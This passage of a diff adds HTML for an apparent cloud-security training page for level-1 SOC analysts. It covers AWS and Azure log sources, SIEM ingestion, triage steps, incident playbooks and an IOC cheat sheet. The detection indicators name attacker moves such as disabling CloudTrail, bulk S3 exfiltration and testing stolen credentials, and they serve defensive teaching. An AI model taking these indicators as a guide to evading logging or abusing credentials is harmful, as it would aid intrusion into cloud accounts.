+          <a class="yt-card" href="https://www.youtube.com/watch?v=nBBEJFmrL4U" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">Capital One Breach — Full Technical Breakdown</div><div class="yt-channel">John Hammond</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=e2-73ZH3Tuo" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">Cloud Credential Attacks & Defenses</div><div class="yt-channel">fwd:cloudsec</div></div>
+          </a>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- MODULE 4 -->
+  <section id="m4-section" class="module-section">
+    <div class="module-header">
+      <div class="module-tag tag-green">Module 4 · Logs & SIEM</div>
+      <h3>📋 Cloud Log Sources & SIEM Ingestion</h3>
+      <p class="goal">Goal: Know where logs come from, what they contain, and how they reach your SIEM.</p>
+    </div>
+    <div class="module-body">
+
+      <div class="topic-card" id="tc-4-1">
+        <div class="topic-header" onclick="toggleTopic('tc-4-1')">
+          <div class="topic-icon" style="background:rgba(52,211,153,.1)">📡</div>
+          <div><div class="topic-title">4.1 Why Cloud Logging is Different</div><div class="topic-subtitle">Everything is API calls — no physical servers to log from</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <ul class="point-list" style="margin-top:12px">
+            <li><strong>No physical servers:</strong> You can't plug in a USB and grab logs. Everything is accessed through the cloud provider's API or console.</li>
+            <li><strong>API-centric logging:</strong> Every action (create user, delete bucket, login, change firewall rule) generates a log entry. Actions = API calls = log events.</li>
+            <li><span class="danger">Logs can be deleted:</span> Attackers can disable CloudTrail or delete log buckets. Detecting this is critical — it means an attack is actively in progress.</li>
+            <li><strong>SIEM is blind without ingestion:</strong> Cloud logs are stored in the cloud provider's platform by default. You must configure them to forward to your SIEM.</li>
+          </ul>
+        </div>
+      </div>
+
+      <!-- AWS Logs -->
+      <div class="topic-card" id="tc-4-2">
+        <div class="topic-header" onclick="toggleTopic('tc-4-2')">
+          <div class="topic-icon" style="background:rgba(251,146,60,.1)">🟠</div>
+          <div><div class="topic-title">4.2 AWS Log Sources</div><div class="topic-subtitle">CloudTrail, CloudWatch, VPC Flow Logs, GuardDuty</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="log-grid" style="margin-top:10px">
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#f97316"></div>
+                <div class="log-name">AWS CloudTrail ⭐ Most Important</div>
+                <div class="log-badge badge-critical">MUST KNOW</div>
+              </div>
+              <div class="log-card-desc">Records every API call in your AWS account — who did what, when, from where. If CloudTrail is disabled, you're flying blind.</div>
+              <div class="log-card-use">🔍 Watch for: ConsoleLogin · CreateUser · AttachRolePolicy · StopLogging</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#38bdf8"></div>
+                <div class="log-name">AWS VPC Flow Logs</div>
+                <div class="log-badge badge-high">HIGH</div>
+              </div>
+              <div class="log-card-desc">Network traffic records — source IP, destination IP, ports, bytes transferred for all traffic in your VPC.</div>
+              <div class="log-card-use">🔍 Use for: C2 communication · port scanning · data exfiltration detection</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#a78bfa"></div>
+                <div class="log-name">AWS GuardDuty</div>
+                <div class="log-badge badge-high">HIGH</div>
+              </div>
+              <div class="log-card-desc">AWS's built-in threat detection. Analyzes CloudTrail, DNS logs, VPC Flow Logs and generates pre-analyzed findings. Findings appear directly in your SIEM.</div>
+              <div class="log-card-use">🔍 Example: "CryptoCurrency:EC2/BitcoinTool.B" · "UnauthorizedAccess:IAMUser"</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#34d399"></div>
+                <div class="log-name">AWS S3 Access Logs</div>
+                <div class="log-badge badge-medium">MEDIUM</div>
+              </div>
+              <div class="log-card-desc">Who accessed which S3 bucket, what files were downloaded/uploaded, source IP, HTTP status codes.</div>
+              <div class="log-card-use">🔍 Use for: unauthorized data access · exfiltration confirmation</div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Azure Logs -->
+      <div class="topic-card" id="tc-4-3">
+        <div class="topic-header" onclick="toggleTopic('tc-4-3')">
+          <div class="topic-icon" style="background:rgba(56,189,248,.1)">🔵</div>
+          <div><div class="topic-title">4.3 Azure Log Sources</div><div class="topic-subtitle">Activity Log, Azure AD Sign-ins, Sentinel, NSG Flow Logs</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="log-grid" style="margin-top:10px">
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#0078d4"></div>
+                <div class="log-name">Azure Activity Log ⭐ (= CloudTrail)</div>
+                <div class="log-badge badge-critical">MUST KNOW</div>
+              </div>
+              <div class="log-card-desc">Management plane operations — who created/deleted/modified resources. The Azure equivalent of AWS CloudTrail.</div>
+              <div class="log-card-use">🔍 Watch for: unauthorized resource creation · policy changes · role assignments</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#00b4d8"></div>
+                <div class="log-name">Azure AD Sign-in Logs</div>
+                <div class="log-badge badge-critical">MUST KNOW</div>
+              </div>
+              <div class="log-card-desc">All login attempts — successful/failed, location, device, MFA status. Essential for detecting impossible travel and brute force.</div>
+              <div class="log-card-use">🔍 Watch for: impossible travel · MFA bypass · logins from new countries</div>
+            </div>
+            <div class="log-card">
+              <div class="log-card-header">
+                <div class="log-dot" style="background:#7c3aed"></div>
+                <div class="log-name">Microsoft Defender for Cloud</div>
+                <div class="log-badge badge-high">HIGH</div>
+              </div>
+              <div class="log-card-desc">Azure's built-in threat detection feeding into Sentinel. Covers VM threats, identity threats, network threats, data threats.</div>
+              <div class="log-card-use">🔍 Findings flow directly into Microsoft Sentinel as security alerts</div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Log Pipeline -->
+      <div class="topic-card" id="tc-4-4">
+        <div class="topic-header" onclick="toggleTopic('tc-4-4')">
+          <div class="topic-icon" style="background:rgba(129,140,248,.1)">🔄</div>
+          <div><div class="topic-title">4.4 How Cloud Logs Get Into Your SIEM</div><div class="topic-subtitle">The full ingestion pipeline — from cloud to alert</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="pipeline" style="margin-top:14px;gap:4px">
+            <div class="pipe-box"><div class="pipe-icon">☁️</div><div class="pipe-content"><div class="pipe-label">Cloud Environment</div><div class="pipe-sub">AWS / Azure / GCP — logs generated per API call</div></div></div>
+            <div class="pipe-arrow">↓</div>
+            <div class="pipe-box"><div class="pipe-icon">📋</div><div class="pipe-content"><div class="pipe-label">Log Source</div><div class="pipe-sub">CloudTrail / Azure Activity Log / GuardDuty / Azure AD</div></div></div>
+            <div class="pipe-arrow">↓</div>
+            <div class="pipe-box"><div class="pipe-icon">🔌</div><div class="pipe-content"><div class="pipe-label">Collection Method</div><div class="pipe-sub">API Polling · Event Streaming (Kinesis) · Native Connector · Syslog Agent</div></div></div>
+            <div class="pipe-arrow">↓</div>
+            <div class="pipe-box" style="background:rgba(56,189,248,.06);border-color:rgba(56,189,248,.25)"><div class="pipe-icon">🖥️</div><div class="pipe-content"><div class="pipe-label" style="color:var(--accent)">SIEM</div><div class="pipe-sub">Splunk · Microsoft Sentinel · QRadar · Elastic</div></div></div>
+            <div class="pipe-arrow">↓</div>
+            <div class="pipe-box"><div class="pipe-icon">⚡</div><div class="pipe-content"><div class="pipe-label">Correlation Rules → Alerts</div><div class="pipe-sub">Normalized logs matched against detection rules</div></div></div>
+            <div class="pipe-arrow">↓</div>
+            <div class="pipe-box" style="background:rgba(52,211,153,.06);border-color:rgba(52,211,153,.25)"><div class="pipe-icon">🧑‍💻</div><div class="pipe-content"><div class="pipe-label" style="color:var(--accent3)">SOC Analyst (YOU)</div><div class="pipe-sub">Triage → Investigate → Escalate or Close</div></div></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Key log fields -->
+      <div class="topic-card" id="tc-4-5">
+        <div class="topic-header" onclick="toggleTopic('tc-4-5')">
+          <div class="topic-icon" style="background:rgba(52,211,153,.1)">🔎</div>
+          <div><div class="topic-title">4.6 Key Fields in Cloud Logs — What to Look For</div><div class="topic-subtitle">The 7 fields you read first in every cloud log</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="code-block" style="margin-top:12px">
+<span class="comment">// CloudTrail event — read these fields first</span>
+{
+  <span class="key">"userIdentity"</span>:     <span class="val">"arn:aws:iam::123456:user/john"</span>,   <span class="comment">// WHO</span>
+  <span class="key">"eventName"</span>:         <span class="val">"CreateUser"</span>,                       <span class="comment">// WHAT action</span>
+  <span class="key">"sourceIPAddress"</span>:   <span class="val">"185.23.44.91"</span>,                     <span class="comment">// WHERE from</span>
+  <span class="key">"eventTime"</span>:         <span class="val">"2024-03-15T02:34:00Z"</span>,             <span class="comment">// WHEN (2AM = suspicious)</span>
+  <span class="key">"userAgent"</span>:         <span class="val">"python-requests/2.28.0"</span>,          <span class="comment">// HOW (script = unusual)</span>
+  <span class="key">"errorCode"</span>:         <span class="val">"AccessDenied"</span>,                     <span class="comment">// FAILED action</span>
+  <span class="key">"requestParameters"</span>: <span class="val">{"userName": "backdoor-admin-99"}</span>   <span class="comment">// DETAILS</span>
+}
+          </div>
+          <ul class="point-list" style="margin-top:14px">
+            <li><span class="warn">userAgent = python-requests or aws-cli:</span> Could be automated script. Not always bad, but flag unusual combinations with off-hours activity.</li>
+            <li><span class="danger">errorCode = AccessDenied × 50+ in 10 min:</span> Reconnaissance or privilege escalation attempt in progress.</li>
+            <li><strong>eventTime at 2–4AM:</strong> Cross-reference with user's timezone. Could be legitimate global team or suspicious.</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="yt-section">
+        <div class="yt-header"><div class="yt-icon">▶</div><h4>Recommended YouTube Videos — Module 4</h4></div>
+        <div class="yt-grid">
+          <a class="yt-card" href="https://www.youtube.com/watch?v=4TrK5lhFbsQ" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">AWS CloudTrail Tutorial — Complete Guide</div><div class="yt-channel">Stephane Maarek</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=g1MJVwWnPc4" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">Microsoft Sentinel — Getting Started</div><div class="yt-channel">John Savill's Tech</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=EDrZNBn_GGQ" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">AWS GuardDuty Tutorial for Beginners</div><div class="yt-channel">Cloud With Raja</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=W7-mBzYMfBg" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">Splunk AWS Add-on — Ingesting CloudTrail</div><div class="yt-channel">Splunk Official</div></div>
+          </a>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- MODULE 5 -->
+  <section id="m5-section" class="module-section">
+    <div class="module-header">
+      <div class="module-tag tag-pink">Module 5 · Incident Response</div>
+      <h3>🚨 Cloud Incident Response for SOC L1</h3>
+      <p class="goal">Goal: Know exactly what to do when a cloud alert fires.</p>
+    </div>
+    <div class="module-body">
+
+      <!-- Triage -->
+      <div class="topic-card open" id="tc-5-1">
+        <div class="topic-header" onclick="toggleTopic('tc-5-1')">
+          <div class="topic-icon" style="background:rgba(244,114,182,.1)">🔍</div>
+          <div><div class="topic-title">5.3 Phase 1 — Triage (Your Core L1 Job)</div><div class="topic-subtitle">The 6 questions to ask in order when an alert fires</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="triage-steps">
+            <div class="triage-step">
+              <div class="triage-num">1</div>
+              <div><div class="tq">True positive or false positive?</div><div class="ta">Cross-reference the alert with the raw log. Is the user, IP, and action expected or unusual?</div></div>
+            </div>
+            <div class="triage-step">
+              <div class="triage-num">2</div>
+              <div><div class="tq">What is the affected resource?</div><div class="ta">IAM identity? Storage bucket? VM? Database? Higher value resource = higher severity.</div></div>
+            </div>
+            <div class="triage-step">
+              <div class="triage-num">3</div>
+              <div><div class="tq">Who is the actor?</div><div class="ta">Internal user? Service account? External IP? Run the IP through AbuseIPDB and VirusTotal.</div></div>
+            </div>
+            <div class="triage-step">
+              <div class="triage-num">4</div>
+              <div><div class="tq">What is the scope?</div><div class="ta">Single resource or multiple? Single account or multiple cloud accounts?</div></div>
+            </div>
+            <div class="triage-step">
+              <div class="triage-num">5</div>
+              <div><div class="tq">What is the timeline?</div><div class="ta">When did it start? Is it ongoing? Pull all related events ±30 minutes of the alert.</div></div>
+            </div>
+            <div class="triage-step">
+              <div class="triage-num">6</div>
+              <div><div class="tq">Classify severity</div><div class="ta">See the severity grid below. When in doubt, escalate up.</div></div>
+            </div>
+          </div>
+          <div class="section-label" style="margin-top:18px">Severity Classification</div>
+          <div class="sev-grid">
+            <div class="sev-card sev-critical-card"><div class="sev-level">🔴 Critical</div><div class="sev-items">Active exfiltration · Admin account compromise · Logging disabled</div></div>
+            <div class="sev-card sev-high-card"><div class="sev-level">🟡 High</div><div class="sev-items">Privilege escalation · New admin IAM user · Unusual bulk API calls</div></div>
+            <div class="sev-card sev-medium-card"><div class="sev-level">🟠 Medium</div><div class="sev-items">Failed login spike · Unusual region access · MFA disabled</div></div>
+            <div class="sev-card sev-low-card"><div class="sev-level">⚪ Low</div><div class="sev-items">Policy changes by known admin · Expected off-hours access</div></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Playbooks -->
+      <div class="topic-card" id="tc-5-2">
+        <div class="topic-header" onclick="toggleTopic('tc-5-2')">
+          <div class="topic-icon" style="background:rgba(248,113,113,.1)">📚</div>
+          <div><div class="topic-title">5.6 Incident Playbooks — 4 Real Scenarios</div><div class="topic-subtitle">Step-by-step response for the most common cloud incidents</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <div class="scenario-tabs" style="margin-top:12px">
+            <div class="scen-tab active" onclick="showScenario(this,'scen-a')">🔑 Exposed AWS Keys</div>
+            <div class="scen-tab" onclick="showScenario(this,'scen-b')">⛏️ Cryptomining</div>
+            <div class="scen-tab" onclick="showScenario(this,'scen-c')">🗄️ Public S3 Bucket</div>
+            <div class="scen-tab" onclick="showScenario(this,'scen-d')">✈️ Impossible Travel</div>
+          </div>
+
+          <div class="scen-panel active" id="scen-a">
+            <div class="playbook-steps">
+              <div class="pb-step"><span class="pb-phase phase-detect">Detect</span><div class="pb-text">GuardDuty: "UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration" — OR alert from AWS Abuse team about keys exposed on GitHub.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-investigate">Investigate</span><div class="pb-text">What API calls were made with the keys? Which services were accessed? Was any data accessed or exfiltrated? When were the keys first used after the leak?</div></div>
+              <div class="pb-step"><span class="pb-phase phase-contain">Contain</span><div class="pb-text">Immediately disable/delete the exposed access keys. Revoke all active sessions for that user. Notify L2/L3.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-eradicate">Eradicate</span><div class="pb-text">Rotate all credentials. Audit all actions taken with the leaked keys. Check if any new IAM users or roles were created.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-lesson">Lesson</span><div class="pb-text">Implement secrets scanning in CI/CD pipeline. Use GitHub secret scanning alerts. Never hardcode credentials.</div></div>
+            </div>
+          </div>
+
+          <div class="scen-panel" id="scen-b">
+            <div class="playbook-steps">
+              <div class="pb-step"><span class="pb-phase phase-detect">Detect</span><div class="pb-text">GuardDuty: "CryptoCurrency:EC2/BitcoinTool.B" — OR unusual AWS cost spike — OR outbound connections to known mining pool IPs.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-investigate">Investigate</span><div class="pb-text">Which EC2 instances are affected? When were they launched? By which IAM user/role? What's their outbound network activity? Check VPC Flow Logs.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-contain">Contain</span><div class="pb-text">Isolate instances by removing from security group (block all inbound/outbound). Disable the IAM role that launched them.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-eradicate">Eradicate</span><div class="pb-text">Terminate malicious instances. Revoke compromised IAM credentials. Identify and patch the initial access vector.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-lesson">Lesson</span><div class="pb-text">Set up AWS Budget alerts. Review IAM permissions — who can launch EC2 instances? Enable GuardDuty on all accounts.</div></div>
+            </div>
+          </div>
+
+          <div class="scen-panel" id="scen-c">
+            <div class="playbook-steps">
+              <div class="pb-step"><span class="pb-phase phase-detect">Detect</span><div class="pb-text">AWS Config rule breach — "S3BucketPublicReadProhibited" — OR CSPM alert — OR external researcher report of exposed data.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-investigate">Investigate</span><div class="pb-text">How long was the bucket public? What data was stored in it? Check S3 access logs for any external downloads. Calculate data at risk.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-contain">Contain</span><div class="pb-text">Immediately set bucket to private. Enable S3 Block Public Access at the account level. Notify legal/compliance team.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-eradicate">Eradicate</span><div class="pb-text">Audit all buckets for similar misconfigurations. Enable S3 Block Public Access globally across all buckets and accounts.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-lesson">Lesson</span><div class="pb-text">Enforce SCPs (Service Control Policies) to prevent public buckets organization-wide. Regular CSPM scans.</div></div>
+            </div>
+          </div>
+
+          <div class="scen-panel" id="scen-d">
+            <div class="playbook-steps">
+              <div class="pb-step"><span class="pb-phase phase-detect">Detect</span><div class="pb-text">Microsoft Sentinel: "Impossible Travel Activity" — OR multiple failed MFA push notifications (MFA fatigue attack pattern).</div></div>
+              <div class="pb-step"><span class="pb-phase phase-investigate">Investigate</span><div class="pb-text">Source IPs of both logins. What did they access after login? Were any new OAuth apps added? Were any email forwarding rules created?</div></div>
+              <div class="pb-step"><span class="pb-phase phase-contain">Contain</span><div class="pb-text">Force sign-out all active sessions for the user. Temporarily disable the account. Revoke all active tokens and refresh tokens.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-eradicate">Eradicate</span><div class="pb-text">Reset password. Re-enroll MFA with phishing-resistant method (FIDO2). Remove any email forwarding rules or OAuth apps added by attacker.</div></div>
+              <div class="pb-step"><span class="pb-phase phase-lesson">Lesson</span><div class="pb-text">Enable Conditional Access policies in Azure AD. Block logins from high-risk countries. Enforce phishing-resistant MFA.</div></div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Evidence checklist -->
+      <div class="topic-card" id="tc-5-3">
+        <div class="topic-header" onclick="toggleTopic('tc-5-3')">
+          <div class="topic-icon" style="background:rgba(52,211,153,.1)">✅</div>
+          <div><div class="topic-title">5.7 Evidence Collection Checklist</div><div class="topic-subtitle">Click each item to mark it complete — before escalating to L2/L3</div></div>
+          <div class="topic-toggle">▼</div>
+        </div>
+        <div class="topic-body">
+          <ul class="checklist" style="margin-top:12px">
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> Alert details from SIEM (screenshot + raw log entry)</li>
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> All related log events (±1 hour window of the incident)</li>
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> Affected resource identifiers (IAM ARN, instance ID, bucket name, user UPN)</li>
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> Source IP addresses run through AbuseIPDB and VirusTotal</li>
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> Timeline of events in chronological order</li>
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> User's normal behavior baseline (what's normal for this account?)</li>
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> Any threat intel hits on IPs, domains, or file hashes involved</li>
+            <li onclick="toggleCheck(this)"><div class="check-box">✓</div> Ticket number created with all evidence attached</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="yt-section">
+        <div class="yt-header"><div class="yt-icon">▶</div><h4>Recommended YouTube Videos — Module 5</h4></div>
+        <div class="yt-grid">
+          <a class="yt-card" href="https://www.youtube.com/watch?v=5FJl4C4HYEk" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">Cloud Incident Response Fundamentals</div><div class="yt-channel">SANS Institute</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=NlZk-OtMJbg" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">AWS Security Incident Response Guide</div><div class="yt-channel">AWS re:Inforce</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=oTq4jkGSXGw" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">Azure Sentinel SOAR Playbooks</div><div class="yt-channel">Microsoft Security</div></div>
+          </a>
+          <a class="yt-card" href="https://www.youtube.com/watch?v=qqoxlN5TNPM" target="_blank">
+            <div class="yt-thumb">▶</div><div><div class="yt-title">How to Triage a Cloud Security Alert</div><div class="yt-channel">Cloud Security Podcast</div></div>
+          </a>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- IOC CHEAT SHEET -->
+  <section id="ioc-section" class="module-section">
+    <div class="module-header">
+      <div class="module-tag tag-pink">Reference</div>
+      <h3>🔴 Critical Cloud IOC Cheat Sheet</h3>
+      <p class="goal">Bookmark this — these are the red flags you'll see on the job daily.</p>
+    </div>
+    <div class="module-body">
+      <div style="overflow-x:auto">
+        <table class="ioc-table">
+          <thead>
+            <tr><th>IOC / Indicator</th><th>What It Means</th><th>Severity</th></tr>
+          </thead>
+          <tbody>
+            <tr><td><span class="ioc-code">StopLogging</span> API call in CloudTrail</td><td>Attacker actively disabling audit logs — attack in progress</td><td><span class="ioc-sev sev-critical">CRITICAL</span></td></tr>
+            <tr><td>New IAM admin user created at 2AM</td><td>Persistence — attacker creating backdoor account</td><td><span class="ioc-sev sev-critical">CRITICAL</span></td></tr>
+            <tr><td>Root account login (AWS)</td><td>Never normal — root should never be used for daily tasks</td><td><span class="ioc-sev sev-critical">CRITICAL</span></td></tr>
+            <tr><td>CloudTrail S3 log bucket deleted</td><td>Active attacker covering their tracks</td><td><span class="ioc-sev sev-critical">CRITICAL</span></td></tr>
+            <tr><td>S3 <span class="ioc-code">GetObject</span> × thousands from external IP</td><td>Data exfiltration in progress — check bytes transferred</td><td><span class="ioc-sev sev-critical">CRITICAL</span></td></tr>
+            <tr><td><span class="ioc-code">GetCallerIdentity</span> by new/unknown IP</td><td>Attacker testing whether stolen credentials work</td><td><span class="ioc-sev sev-high">HIGH</span></td></tr>
+            <tr><td>AccessDenied errors × 50+ in 10 minutes</td><td>Reconnaissance or privilege escalation attempt</td><td><span class="ioc-sev sev-high">HIGH</span></td></tr>
+            <tr><td>Login from impossible geographic location</td><td>Account compromise — stolen credentials or session token</td><td><span class="ioc-sev sev-high">HIGH</span></td></tr>
+            <tr><td>New security group rule opening <span class="ioc-code">0.0.0.0/0</span></td><td>Attacker opening persistent backdoor network access</td><td><span class="ioc-sev sev-high">HIGH</span></td></tr>
+            <tr><td>EC2 connecting to known mining pool IP</td><td>Cryptojacking — unauthorized compute use</td><td><span class="ioc-sev sev-high">HIGH</span></td></tr>
+          </tbody>
+        </table>
+      </div>
+    </div>
+  </section>
+
+  <!-- SKIP SECTION -->
+  <section id="skip-section" class="module-section">
+    <div class="module-header">
+      <div class="module-tag tag-blue">Reference</div>
+      <h3>⏭️ What to Skip (For SOC L1)</h3>
+      <p class="goal">These topics are for cloud engineers and architects — not L1 analysts. Save these for later.</p>
+    </div>
+    <div class="module-body">
+      <div class="skip-section">
+        <h5>🚫 Skip These Now — Learn Later</h5>
+        <div class="skip-list">
+          <div class="skip-item">Building VPCs from scratch</div>
+          <div class="skip-item">Terraform / IaC</div>
+          <div class="skip-item">Container orchestration (Kubernetes deployment)</div>
+          <div class="skip-item">DevSecOps CI/CD pipelines</div>
+          <div class="skip-item">Cloud cost optimization</div>
+          <div class="skip-item">Multi-cloud architecture design</div>
+          <div class="skip-item">CCSP / advanced cloud certifications</div>
+        </div>
+      </div>
+
+      <div class="hands-on" style="margin-top:20px">
+        <h5>✅ Focus On These Instead</h5>
+        <p>Detecting attacks on cloud · Reading CloudTrail and Azure AD logs · Understanding IAM misconfigurations · Triaging GuardDuty and Sentinel alerts · Writing SIEM queries to investigate cloud incidents · Knowing what normal looks like so you can spot abnormal.</p>
+      </div>
+    </div>
+  </section>
+
+</main>
+</div>
+
+<script>
+// ── Navigation ──
+function showSection(id) {
+  document.querySelectorAll('.module-section').forEach(s => s.classList.remove('active'));
+  document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+  const sec = document.getElementById(id + '-section');
+  if (sec) sec.classList.add('active');
+  const nav = document.querySelector(`.nav-item[data-section="${id}"]`);
+  if (nav) nav.classList.add('active');
+  window.scrollTo(0, 0);
+  updateProgress();
+}
+
+// ── Topic accordion ──
+function toggleTopic(id) {
+  const card = document.getElementById(id);
+  card.classList.toggle('open');
+}
+
+// ── Attack step detail ──
+function showAttackStep(el, text) {
+  document.querySelectorAll('.attack-step').forEach(s => s.classList.remove('active'));
+  el.classList.add('active');
+  const detail = document.getElementById('attackDetail');
+  const stepName = el.querySelector('.step-name').textContent;
+  detail.innerHTML = `<strong style="color:var(--accent)">${stepName}:</strong> ${text}`;
+}
+
+// ── Scenario tabs ──
+function showScenario(tab, id) {
+  document.querySelectorAll('.scen-tab').forEach(t => t.classList.remove('active'));
+  document.querySelectorAll('.scen-panel').forEach(p => p.classList.remove('active'));
+  tab.classList.add('active');
+  document.getElementById(id).classList.add('active');
+}
+
+// ── Checklist ──
+function toggleCheck(li) {
+  li.classList.toggle('checked');
+  updateProgress();
+}
+
+// ── Progress ──
+function updateProgress() {
+  const total = document.querySelectorAll('.checklist li').length;
+  const done = document.querySelectorAll('.checklist li.checked').length;
+  const fill = document.getElementById('progressFill');
+  if (total > 0) fill.style.width = (done / total * 100) + '%';
+}
+
+// ── Open first topic in active module on load ──
+document.addEventListener('DOMContentLoaded', () => {
+  const firstCards = document.querySelectorAll('.topic-card:not(.open)');
+  // keep open ones open, just init
+});
+</script>
+</body>
+</html>
